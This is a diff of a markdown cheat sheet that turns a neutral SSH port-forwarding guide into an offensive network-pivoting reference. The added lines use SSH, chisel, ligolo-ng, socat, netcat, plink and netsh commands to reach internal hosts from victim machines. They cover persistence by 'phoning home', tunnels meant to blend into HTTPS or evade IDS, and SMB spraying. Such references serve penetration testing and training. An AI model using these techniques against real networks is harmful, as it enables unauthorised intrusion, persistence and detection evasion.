@@ -37,37 +37,41 @@ Port forwarding carries traffic through a reachable intermediate host. Local for
 
 <details open>
 
-<summary>SSH Local and Remote Forwarding</summary>
+<summary>SSH Local Forward (-L)</summary>
 
-{% code title="Forward an internal web port locally" overflow="wrap" %}
-```bash
-ssh -N -L 127.0.0.1:18080:10.20.0.15:8080 analyst@192.0.2.10
+{% code title="Local forward: traffic enters YOUR machine, exits at the SSH server." overflow="wrap" %}
+```text
+ssh -L 8080:127.0.0.1:80 user@pivot
 ```
 {% endcode %}
 
-{% code title="Forward a database connection" overflow="wrap" %}
-```bash
-ssh -N -L 127.0.0.1:15432:10.20.0.16:5432 analyst@192.0.2.10
+{% code title="The destination is resolved from the SSH server&#x27;s perspective." overflow="wrap" %}
+```text
+ssh -L 3306:10.10.10.5:3306 user@pivot
 ```
 {% endcode %}
 
-The second loopback address is interpreted from the SSH client side.
-
-{% code title="Expose a local web service on remote loopback" overflow="wrap" %}
-```bash
-ssh -N -R 127.0.0.1:18080:127.0.0.1:8000 analyst@192.0.2.10
+{% code title="Default sshd only allows remote bind if GatewayPorts yes/clientspecified." overflow="wrap" %}
+```text
+ssh -L 0.0.0.0:8080:10.10.10.5:80 user@pivot
 ```
 {% endcode %}
 
-{% code title="Fail if a requested listener cannot bind" overflow="wrap" %}
-```bash
-ssh -N -o ExitOnForwardFailure=yes -L 127.0.0.1:18080:10.20.0.15:8080 analyst@192.0.2.10
+{% code title="-N keeps the channel open without spawning a command." overflow="wrap" %}
+```text
+ssh -N -f -L 445:10.10.10.5:445 user@pivot
 ```
 {% endcode %}
 
-{% code title="Use one jump host for a direct SSH session" overflow="wrap" %}
-```bash
-ssh -J analyst@192.0.2.10 operator@10.20.0.25
+{% code title="Chain multiple -L flags in one session to expose several internal services at once." overflow="wrap" %}
+```text
+ssh -L 8443:internal.corp:443 -L 5985:dc01:5985 user@pivot
+```
+{% endcode %}
+
+{% code title="Use the local forward: tools target 127.0.0.1:&lt;localport&gt;, traffic tunnels to the internal host." overflow="wrap" %}
+```text
+smbclient -L //127.0.0.1 -p 445 -U user
 ```
 {% endcode %}
 
@@ -75,81 +79,263 @@ ssh -J analyst@192.0.2.10 operator@10.20.0.25
 
 <details open>
 
-<summary>SOCKS and DNS</summary>
+<summary>SSH Remote Forward (-R)</summary>
 
-{% code title="Start a loopback-only dynamic forward" overflow="wrap" %}
-```bash
-ssh -N -D 127.0.0.1:1080 analyst@192.0.2.10
+{% code title="Remote forward: the listener opens on the SSH SERVER (attacker)." overflow="wrap" %}
+```text
+ssh -R 9001:127.0.0.1:9001 user@attacker
 ```
 {% endcode %}
 
-{% code title="Send DNS resolution through SOCKS" overflow="wrap" %}
-```bash
-curl --socks5-hostname 127.0.0.1:1080 'http://intranet.example.test/'
+{% code title="Classic when outbound SSH from the victim is allowed but inbound is blocked." overflow="wrap" %}
+```text
+ssh -R 8888:10.10.10.5:80 user@attacker
 ```
 {% endcode %}
 
-This resolves the hostname locally; internal names may fail or resolve differently.
-
-{% code title="Use local DNS with SOCKS instead" overflow="wrap" %}
-```bash
-curl --socks5 127.0.0.1:1080 'http://intranet.example.test/'
+{% code title="Reverse SOCKS without any extra tooling — use with proxychains." overflow="wrap" %}
+```text
+ssh -R 1080 user@attacker
 ```
 {% endcode %}
 
-{% code title="Configure a ProxyChains SOCKS endpoint" overflow="wrap" %}
-```ini
-strict_chain
-proxy_dns
-[ProxyList]
+{% code title="Edit /etc/ssh/sshd_config on the attacker, then restart sshd." overflow="wrap" %}
+```text
+ssh -N -R 0.0.0.0:3389:10.10.10.5:3389 user@attacker
+```
+{% endcode %}
+
+{% code title="Phone home so the attacker can SSH back into the victim via the attacker&#x27;s localhost:2222 (persistence/foothold)." overflow="wrap" %}
+```text
+ssh -R 2222:127.0.0.1:22 user@attacker
+```
+{% endcode %}
+
+{% code title="sshd_config directive on the listening end — required to bind -R/-D forwards on non-loopback interfaces." overflow="wrap" %}
+```text
+GatewayPorts yes
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>SSH Dynamic / SOCKS (-D)</summary>
+
+{% code title="The single most useful pivot primitive: dynamic = SOCKS." overflow="wrap" %}
+```text
+ssh -D 1080 user@pivot
+```
+{% endcode %}
+
+{% code title="SOCKS bound on all interfaces (no shell) for team use; combine with proxychains/Burp upstream proxy." overflow="wrap" %}
+```text
+ssh -N -D 0.0.0.0:1080 user@pivot
+```
+{% endcode %}
+
+{% code title="ProxyJump (-J) replaces fragile -t ssh ... ssh chains." overflow="wrap" %}
+```text
+ssh -D 1080 -J jumphost user@pivot
+```
+{% endcode %}
+
+{% code title="Always -sT -Pn over SOCKS; -sS and ping won&#x27;t traverse it." overflow="wrap" %}
+```text
+proxychains nmap -sT -Pn -n 10.10.10.0/24
+```
+{% endcode %}
+
+{% code title="Spray/enumerate SMB internally through the dynamic forward." overflow="wrap" %}
+```text
+proxychains crackmapexec smb 10.10.10.0/24
+```
+{% endcode %}
+
+{% code title="Native SOCKS support in curl — resolve DNS on the proxy side (-hostname) to avoid DNS leaks." overflow="wrap" %}
+```text
+curl --socks5-hostname 127.0.0.1:1080 http://internal/
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>chisel (Reverse SOCKS &amp; Forwards)</summary>
+
+{% code title="Single static Go binary — drop it anywhere, no deps." overflow="wrap" %}
+```text
+chisel server -p 8080 --reverse  # attacker
+```
+{% endcode %}
+
+{% code title="Best when the victim has no inbound but allows outbound 8080/443." overflow="wrap" %}
+```text
+chisel client 10.10.14.2:8080 R:socks  # victim
+```
+{% endcode %}
+
+{% code title="Reverse single-port forward — surface an internal RDP host on the attacker&#x27;s port 3389." overflow="wrap" %}
+```text
+chisel client 10.10.14.2:8080 R:3389:10.10.10.5:3389
+```
+{% endcode %}
+
+{% code title="Expose a service bound to the victim&#x27;s loopback on the attacker&#x27;s port 8000." overflow="wrap" %}
+```text
+chisel client 10.10.14.2:8080 R:8000:127.0.0.1:8000
+```
+{% endcode %}
+
+{% code title="Run over 443 with a Let&#x27;s Encrypt cert so the tunnel blends into HTTPS egress." overflow="wrap" %}
+```text
+chisel server -p 443 --reverse --tls-domain x.com
+```
+{% endcode %}
+
+{% code title="Authenticated client with keepalive so idle NAT/firewall states don&#x27;t drop the tunnel." overflow="wrap" %}
+```text
+chisel client --auth user:pass --keepalive 25s host:8080 R:socks
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>ligolo-ng (TUN Interface)</summary>
+
+{% code title="ligolo routes via a real interface — no proxychains, full TCP/UDP/ICMP." overflow="wrap" %}
+```text
+sudo ip tuntap add user $USER mode tun ligolo && sudo ip link set ligolo up
+```
+{% endcode %}
+
+{% code title="Start the ligolo-ng proxy/listener with a self-signed cert on the attacker." overflow="wrap" %}
+```text
+./proxy -selfcert -laddr 0.0.0.0:11601  # attacker
+```
+{% endcode %}
+
+{% code title="Run the agent on the victim; it dials back and registers a session in the proxy console." overflow="wrap" %}
+```text
+./agent -connect 10.10.14.2:11601 -ignore-cert  # victim
+```
+{% endcode %}
+
+{% code title="Run &#x27;ifconfig&#x27;/&#x27;autoroute&#x27; inside the session to enumerate reachable subnets." overflow="wrap" %}
+```text
+session  →  start
+```
+{% endcode %}
+
+{% code title="This is why ligolo beats SOCKS: native routing, no -sT limitation." overflow="wrap" %}
+```text
+sudo ip route add 10.10.10.0/24 dev ligolo
+```
+{% endcode %}
+
+{% code title="Agent-side listener: forward a victim-network port back to the attacker (e.g. catch a reverse shell from deeper hosts)." overflow="wrap" %}
+```text
+listener_add --addr 0.0.0.0:1234 --to 127.0.0.1:4444
+```
+{% endcode %}
+
+{% code title="Use ligolo&#x27;s magic 240.0.0.1 to reach services on the agent host&#x27;s own loopback (127.0.0.1)." overflow="wrap" %}
+```text
+sudo ip route add 240.0.0.1/32 dev ligolo
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>socat / netcat Relays</summary>
+
+{% code title="fork handles concurrent connections; reuseaddr avoids TIME_WAIT bind errors." overflow="wrap" %}
+```text
+socat TCP-LISTEN:8080,fork,reuseaddr TCP:10.10.10.5:80
+```
+{% endcode %}
+
+{% code title="Loopback relay to redirect a reverse shell that can only reach the pivot&#x27;s localhost." overflow="wrap" %}
+```text
+socat TCP-LISTEN:9001,fork TCP:127.0.0.1:9001 &
+```
+{% endcode %}
+
+{% code title="Encrypt a relay leg with TLS to evade plaintext IDS inspection on the wire." overflow="wrap" %}
+```text
+socat TCP-LISTEN:443,fork,reuseaddr OPENSSL:attacker:443,verify=0
+```
+{% endcode %}
+
+{% code title="Bridge a non-SOCKS-aware tool onto an existing SOCKS proxy (here Tor/SSH on 9050)." overflow="wrap" %}
+```text
+socat TCP-LISTEN:1080,fork SOCKS4A:127.0.0.1:%h:%p,socksport=9050
+```
+{% endcode %}
+
+{% code title="Fallback for minimal environments; one connection at a time." overflow="wrap" %}
+```text
+mknod /tmp/f p; nc -lvp 8080 < /tmp/f | nc 10.10.10.5 80 > /tmp/f
+```
+{% endcode %}
+
+{% code title="On Windows pivots, Meterpreter&#x27;s &#x27;portfwd add -l 3389 -p 3389 -r 10.10.10.5&#x27; gives a clean local forward without dropping binaries." overflow="wrap" %}
+```text
+rinetd / portfwd (Meterpreter)
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>proxychains, sshuttle &amp; Helpers</summary>
+
+{% code title="Use socks5 (not socks4) so remote DNS works." overflow="wrap" %}
+```text
 socks5 127.0.0.1 1080
 ```
 {% endcode %}
 
-SOCKS does not carry raw SYN scans or ordinary ICMP discovery.
-
-{% code title="Run a TCP-connect check through ProxyChains" overflow="wrap" %}
-```bash
-proxychains4 nmap -sT -Pn -n -p 80,443 10.20.0.15
+{% code title="Enable in proxychains4.conf to resolve hostnames through the proxy and prevent DNS leaks revealing your targets." overflow="wrap" %}
+```text
+proxy_dns
 ```
 {% endcode %}
 
-</details>
-
-<details open>
-
-<summary>Multiple Hops and Troubleshooting</summary>
-
-{% code title="Forward through two SSH jump hosts" overflow="wrap" %}
-```bash
-ssh -N -J analyst@192.0.2.10,operator@10.20.0.25 -L 127.0.0.1:18080:10.30.0.15:8080 reviewer@10.30.0.25
+{% code title="Set in proxychains4.conf to skip dead proxies in a multi-hop chain (vs strict_chain which fails if any is down)." overflow="wrap" %}
+```text
+dynamic_chain
 ```
 {% endcode %}
 
-{% code title="Keep a tunnel responsive to connection loss" overflow="wrap" %}
-```bash
-ssh -N -o ServerAliveInterval=30 -o ServerAliveCountMax=3 -L 127.0.0.1:18080:10.20.0.15:8080 analyst@192.0.2.10
+{% code title="-f loads a per-hop config so you can manage stacked SOCKS proxies (double pivot) cleanly." overflow="wrap" %}
+```text
+proxychains4 -f ./pc-hop2.conf nmap -sT -Pn 172.16.0.0/24
 ```
 {% endcode %}
 
-{% code title="Inspect SSH negotiation and channel failures" overflow="wrap" %}
-```bash
-ssh -vv -N -L 127.0.0.1:18080:10.20.0.15:8080 analyst@192.0.2.10
+{% code title="Needs Python on the pivot; far smoother than per-tool SOCKS wrapping." overflow="wrap" %}
+```text
+sshuttle -r user@pivot 10.10.10.0/24
 ```
 {% endcode %}
 
-{% code title="Verify the local listener and application" overflow="wrap" %}
-```bash
-ss -lnt | grep ':18080'
-curl --max-time 10 'http://127.0.0.1:18080/'
+{% code title="PuTTY&#x27;s CLI for reverse forwards from Windows victims without OpenSSH installed." overflow="wrap" %}
+```text
+plink.exe -R 1080 -l user -pw pass attacker
 ```
 {% endcode %}
 
-A successful local bind does not prove the jump host can reach the final destination.
-
-{% code title="Test reachability from the jump host" overflow="wrap" %}
-```bash
-ssh analyst@192.0.2.10 'nc -vz -w 3 10.20.0.15 8080'
+{% code title="Remove with &#x27;netsh interface portproxy reset&#x27;." overflow="wrap" %}
+```text
+netsh interface portproxy add v4tov4 listenport=3389 connectaddress=10.10.10.5 connectport=3389
 ```
 {% endcode %}
 
